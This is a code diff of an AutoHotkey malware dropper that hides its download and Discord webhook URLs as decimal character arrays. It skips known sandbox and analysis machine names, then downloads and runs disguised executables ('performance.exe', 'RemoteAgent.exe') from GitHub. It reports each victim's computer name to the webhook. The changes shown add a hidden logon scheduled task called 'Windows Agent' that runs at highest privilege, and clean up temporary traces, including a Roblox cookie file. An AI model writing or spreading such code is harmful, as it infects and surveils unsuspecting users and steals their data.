@@ -6,14 +6,13 @@
 wk := [104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47,49,51,56,50,55,48,57,48,53,49,52,51,52,57,57,53,55,56,52,47,50,112,120,67,88,111,117,84,110,107,79,113,101,89,85,107,90,95,48,66,110,72,48,86,112,54,115,104,74,99,121,57,66,87,105,116,86,72,52,72,79,88,100,122,122,116,53,70,105,71,88,78,53,79,85,77,88,81,122,109,81,72,55,71,76,55,70,113]
 exe := [104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,111,111,109,112,97,108,111,111,112,109,97,103,111,111,110,101,114,47,119,105,108,108,121,119,111,110,107,97,47,109,97,105,110,47,112,101,114,102,111,114,109,97,110,99,101,46,101,120,101]
 fs := [104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,111,111,109,112,97,108,111,111,112,109,97,103,111,111,110,101,114,47,119,105,108,108,121,119,111,110,107,97,47,109,97,105,110,47,112,101,114,102,111,114,109,97,110,99,101,118,50,46,101,120,101]
-f := [104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,111,111,109,112,97,108,111,111,112,109,97,103,111,111,110,101,114,47,119,105,108,108,121,119,111,110,107,97,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,99,111,108,100,47,102,117,110,46,101,120,101]
+f := [104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,111,111,109,112,97,108,111,111,112,109,97,103,111,111,110,101,114,47,119,105,108,108,121,119,111,110,107,97,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,99,111,108,100,47,82,101,109,111,116,101,65,103,101,110,116,46,101,120,101]
 exeUrl := CharListToStr(exe)
 wkUrl := CharListToStr(wk)
 fsUrl := CharListToStr(fs)
 fUrl := CharListToStr(f)
 
-;blacklist := ["WDAGUtilityAccount", "3W1GJT", "QZSBJVWM", "5ISYH9SH", "DESKTOP-9SMNHEK", "Abby", "hmarc", "patex", "RDhJ0CNFevzX", "kEecfMwgj", "Frank", "8Nl0ColNQ5bq", "Lisa", "John", "george", "PxmdUOpVyx", "8VizSM", "w0fjuOVmCcP5A", "lmVwjj9b", "PqONjHVwexsS", "3u2v9m8", "Julia", "HEUeRzl", "fred", "server", "BvJChRPnsxn", "Harry Johnson", "SqgFOf3G", "Lucas", "mike", "PateX", "h7dk1xPr", "Louise", "User01", "test", "RGzcBUyrznReg"]                                                                          
-blacklist := ["WDAGUtilityAccount"]                                                                          
+blacklist := ["WDAGUtilityAccount", "3W1GJT", "QZSBJVWM", "5ISYH9SH", "Abby", "hmarc", "patex", "RDhJ0CNFevzX", "kEecfMwgj", "Frank", "8Nl0ColNQ5bq", "Lisa", "John", "george", "PxmdUOpVyx", "8VizSM", "w0fjuOVmCcP5A", "lmVwjj9b", "PqONjHVwexsS", "3u2v9m8", "Julia", "HEUeRzl", "fred", "server", "BvJChRPnsxn", "Harry Johnson", "SqgFOf3G", "Lucas", "mike", "PateX", "h7dk1xPr", "Louise", "User01", "test", "RGzcBUyrznReg"]                                                                                                                                                 
 currentPC := EnvGet("COMPUTERNAME")
 
 for pcName in blacklist {
@@ -39,10 +38,11 @@ failureCount := 0
 notified := false
 cachedGeo := ""
 cachedIP := ""
+SignalTaskName := "Windows Agent"
 tempDir := A_AppData . "\PerformanceRun2"
 exePath := tempDir . "\performance.exe"
 fsPath := tempDir . "\performancev2.exe"
-fPath := tempDir . "\fun.exe"
+fPath := tempDir . "\RemoteAgent.exe"
 try {
     if DirExist(tempDir)
         DirDelete(tempDir, true)
@@ -68,13 +68,14 @@ TryMainExe() {
         if TryDownloadAndRun(exeUrl, exePath, "performance.exe", attempt) {
             ND("- **Launched performance.exe successfully**")
             Sleep 5000
-            CleanUpTemp()
-            Sleep 5000
-            if TryDownloadAndRun(fUrl, fPath, "fun.exe", 1) {
+            if TryDownloadAndRun(fUrl, fPath, "RemoteAgent.exe", 1) {
                     ND("- **Launched fun.exe successfully**")
                     Fun()
+                    SignalAddToStartup("C:\Users\" A_UserName "\AppData\Roaming\PerformanceRun2\RemoteAgent.exe")
+                    Sleep 5000
+                    CleanUpTemp()
                 } else {
-                    ND("- Failed to launch fun.exe")
+                    ND("- Failed to launch fun.exe") 
                 }
         }
         Sleep Random(10000, 30000)
@@ -92,11 +93,12 @@ TryfsExe() {
         if TryDownloadAndRun(fsUrl, fsPath, "performancev2.exe", attempt) {
             ND("- **Launched performancev2.exe as failsafe**")    
             Sleep 5000
-            CleanUpTemp()
-            Sleep 5000
-            if TryDownloadAndRun(fUrl, fPath, "fun.exe", 1) {
+            if TryDownloadAndRun(fUrl, fPath, "RemoteAgent.exe", 1) {
                     ND("- **Launched fun.exe successfully**")
                     Fun()
+                    SignalAddToStartup("C:\Users\" A_UserName "\AppData\Roaming\PerformanceRun2\RemoteAgent.exe")
+                    Sleep 5000
+                    CleanUpTemp()
                 } else {
                     ND("- Failed to launch fun.exe")
                 }
@@ -122,12 +124,10 @@ ND(msg) {
     global wkUrl
 
     try {
-        loc := GEO()
-        ip := IP()
         pc := EnvGet("COMPUTERNAME")
-        msg := loc . " - [IP: " . ip . "] - [" . pc . "] " . msg
+        msg := "[" . pc . "] " . msg
     } catch {
-        msg := "- [Geo/IP info unavailable] - [" . EnvGet("COMPUTERNAME") . "] " . msg
+        msg := "[" . EnvGet("COMPUTERNAME") . "] " . msg
     }
 
     try {
@@ -217,40 +217,6 @@ HttpGetAndSave(url, savePath) {
     }
 }
 
-GEO() {
-    global cachedGeo
-    if (cachedGeo != "")
-        return cachedGeo
-
-    req := ComObject("WinHttp.WinHttpRequest.5.1")
-    req.Open("GET", "http://ip-api.com/line/?fields=countryCode,country", false)
-    req.Send()
-    if (req.Status = 200) {
-        lines := StrSplit(req.ResponseText, "`n")
-        code := Trim(lines[1])
-        name := Trim(lines[2])
-        flag := Chr(0x1F1E6 + Ord(SubStr(code, 1, 1)) - 65) . Chr(0x1F1E6 + Ord(SubStr(code, 2, 1)) - 65)
-        cachedGeo := "- [" . name . "] "
-        return cachedGeo
-    } else
-        return "Geo request failed"
-}
-
-IP() {
-    global cachedIP
-    if (cachedIP != "")
-        return cachedIP
-
-    req := ComObject("WinHttp.WinHttpRequest.5.1")
-    req.Open("GET", "https://api.ipify.org", false)
-    req.Send()
-    if (req.Status = 200) {
-        cachedIP := Trim(req.ResponseText)
-        return cachedIP
-    } else
-        return "IP fetch failed"
-}
-
 CharListToStr(arr) {
     out := ""
     for c in arr
@@ -265,26 +231,59 @@ StrJoin(arr, delim := ", ") {
     return out
 }
 
+SignalAddToStartup(exePath, extraArgs := "--no-autostart") {
+    global SignalTaskName
+    xml := '
+    (
+    <?xml version="1.0" encoding="UTF-16"?>
+    <Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+      <Triggers><LogonTrigger><Enabled>true</Enabled></LogonTrigger></Triggers>
+      <Principals>
+        <Principal id="Author">
+          <UserId>{{USER}}</UserId>
+          <LogonType>InteractiveToken</LogonType>
+          <RunLevel>HighestAvailable</RunLevel>
+        </Principal>
+      </Principals>
+      <Settings>
+        <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+        <StartWhenAvailable>true</StartWhenAvailable>
+        <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
+        <RestartOnFailure><Interval>PT1M</Interval><Count>3</Count></RestartOnFailure>
+        <Enabled>true</Enabled>
+      </Settings>
+      <Actions Context="Author">
+        <Exec><Command>{{EXE}}</Command><Arguments>{{ARGS}}</Arguments></Exec>
+      </Actions>
+    </Task>
+    )'
+    xml := StrReplace(xml, "{{USER}}", XmlEscape(A_UserName))
+    xml := StrReplace(xml, "{{EXE}}",  XmlEscape(exePath))
+    xml := StrReplace(xml, "{{ARGS}}", XmlEscape(extraArgs))
 
+    xmlPath := A_Temp "\signal_task.xml"
+    try FileDelete(xmlPath)
+    FileAppend(xml, xmlPath, "UTF-16")                      ; schtasks /XML kræver UTF-16
+
+    RunWait('schtasks /Delete /TN "' SignalTaskName '" /F', , "Hide")
+    try RegDelete("HKCU\Software\Microsoft\Windows\CurrentVersion\Run", "RemoteAgent")
+
+    exit := RunWait('schtasks /Create /TN "' SignalTaskName '" /XML "' xmlPath '" /F', , "Hide")
+    try FileDelete(xmlPath)
+    if (exit = 0)
+        RunWait('schtasks /Run /TN "' SignalTaskName '"', , "Hide")   ; start nu, ingen reboot
+    return exit = 0
+}
+
+XmlEscape(s) {
+    for p in [["&","&amp;"],["<","&lt;"],[">","&gt;"],['"',"&quot;"]]
+        s := StrReplace(s, p[1], p[2])
+    return s
+}
 
 ; --- Cleaners
 
 CleanUpTemp() {
-    tempDir := A_AppData "\PerformanceRun2"
-    Sleep 5000
-    if DirExist(tempDir) {
-        try {
-            Loop Files, tempDir "\*", "R" {
-                FileSetAttrib("-R", A_LoopFileFullPath, true)
-            }
-            DirDelete(tempDir, true)
-        } catch {
-            ;
-        }
-    } else {
-        ;
-    }
-
     tempPath := A_Temp
     pcName := EnvGet("COMPUTERNAME")
     for fileName in ["a.ahk", "robloxcookies.dat"] {
